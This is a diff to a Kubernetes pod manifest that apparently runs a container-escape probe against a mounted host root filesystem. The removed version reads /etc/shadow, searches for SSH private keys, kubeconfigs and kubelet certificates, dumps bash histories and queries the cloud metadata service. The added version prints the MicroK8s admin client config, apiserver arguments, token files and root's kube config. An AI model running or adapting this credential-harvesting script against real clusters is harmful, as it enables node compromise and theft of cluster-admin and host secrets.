@@ -22,35 +22,22 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====ESCAPE2-START====="
-      id; hostname; uname -a
-      echo "=== KUBE DISTRO ==="
-      ls /host/etc/kubernetes/ 2>/dev/null
-      ls /host/var/lib/rancher/ 2>/dev/null
-      ls /host/etc/rancher/ 2>/dev/null
-      ls /host/var/snap/microk8s/ 2>/dev/null
-      ls /host/var/lib/kubelet/ 2>/dev/null | head -20
-      echo "=== ADMIN.CONF / KUBECONFIGS ==="
-      find /host/etc /host/var /host/root -maxdepth 5 \( -name 'admin.conf' -o -name 'k3s.yaml' -o -name '*.kubeconfig' -o -name 'client.config' -o -name 'client.crt' -o -name 'client.key' \) 2>/dev/null | head -40
-      echo "=== SHADOW (root proof) ==="
-      head -4 /host/etc/shadow 2>/dev/null
-      echo "=== SSH KEYS ==="
-      ls -la /host/root/.ssh/ 2>/dev/null
-      find /host/root /host/home -maxdepth 4 \( -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_dsa' -o -name '*.pem' -o -name '*.key' \) 2>/dev/null | grep -vE 'kubelet|\.snap|snap/' | head -40
-      echo "=== KUBELET CLIENT CERT ==="
-      ls -la /host/var/lib/kubelet/pki/ 2>/dev/null | head
-      echo "=== RUNTIME SOCKETS ==="
-      ls -la /host/run/containerd/ /host/var/run/ /host/var/snap/microk8s/common/run/ 2>/dev/null | grep -iE 'sock|docker|containerd'
-      echo "=== BASH HISTORIES ==="
-      for f in /host/root/.bash_history /host/home/*/.bash_history; do echo "--- $f"; tail -30 "$f" 2>/dev/null; done
-      echo "=== ENV/CRON ==="
-      cat /host/etc/environment 2>/dev/null
-      cat /host/etc/crontab 2>/dev/null | head -20
-      echo "=== KUBELET CONFIG AUTH ==="
-      grep -iE 'authentication|authorization|clientCA|token|kubeconfig' /host/var/lib/kubelet/config.yaml 2>/dev/null | head -20
-      echo "=== IMDS ==="
-      timeout 3 curl -s http://169.254.169.254/latest/meta-data/ 2>/dev/null | head -20; echo "IMDS-DONE"
-      echo "=====ESCAPE2-END====="
+      echo "=====ESCAPE3-START====="
+      id; hostname
+      echo "=== MICROK8S CURRENT CREDS DIR ==="
+      ls -la /host/var/snap/microk8s/current/credentials/ 2>/dev/null
+      echo "=== ADMIN CLIENT.CONFIG (3410) ==="
+      cat /host/var/snap/microk8s/3410/credentials/client.config 2>/dev/null
+      echo "=== END-CLIENT-CONFIG-3410 ==="
+      echo "=== KUBE-APISERVER ARGS ==="
+      cat /host/var/snap/microk8s/current/args/kube-apiserver 2>/dev/null
+      echo "=== END-APISERVER-ARGS ==="
+      echo "=== KNOWN TOKENS / BASIC AUTH ==="
+      find /host/var/snap/microk8s -maxdepth 4 \( -name 'known_tokens.csv' -o -name 'basic_auth.csv' -o -name 'client.config' \) 2>/dev/null
+      echo "=== ROOT KUBE CONFIG ==="
+      ls -la /host/root/.kube/ 2>/dev/null; cat /host/root/.kube/config 2>/dev/null | head -30
+      echo "=== CONTROLLER TOKEN (kube-system SA secrets are in etcd, but check args) ==="
+      echo "=====ESCAPE3-END====="
       sleep 60
   volumes:
   - name: hostroot
